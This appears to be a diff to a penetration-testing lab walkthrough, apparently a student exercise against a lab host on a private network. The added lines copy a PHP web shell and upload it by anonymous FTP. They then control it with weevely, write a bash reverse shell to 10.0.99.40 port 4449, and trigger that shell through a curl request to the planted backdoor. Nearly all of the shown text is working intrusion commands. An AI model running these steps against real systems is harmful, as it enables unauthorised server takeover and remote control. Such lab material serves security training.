@@ -46,7 +46,15 @@ ls /
 
 * Open Pippin back up with weevely in a new terminal page
 ```
-weevely http://10.0.5.25/upload/sarah-backdoor2.php pass
+cp /usr/share/webshells/php/simple-backdoor.php .
+mv simple-backdoor.php sarah-backdoor3.php
+ftp -i 10.0.5.25 (user=anonymous, no pass)
+ftp> cd upload
+ftp> put sarah-backdoor3.php
+ls
+exit
+
+weevely http://10.0.5.25/upload/sarah-backdoor3.php pass
 echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
 chmod 777 sarah-script.sh
 ^C (to. exit)
@@ -62,7 +70,7 @@ nc -nlvp 4449
 ```
 ```
 // Terminal Window 1
-curl 'http://10.0.5.25/upload/sarah-backdoor2.php?cmd=./sarah-script.sh'  
+curl 'http://10.0.5.25/upload/sarah-backdoor3.php?cmd=./sarah-script.sh'  
 ```
 ```
 // Terminal Window 2
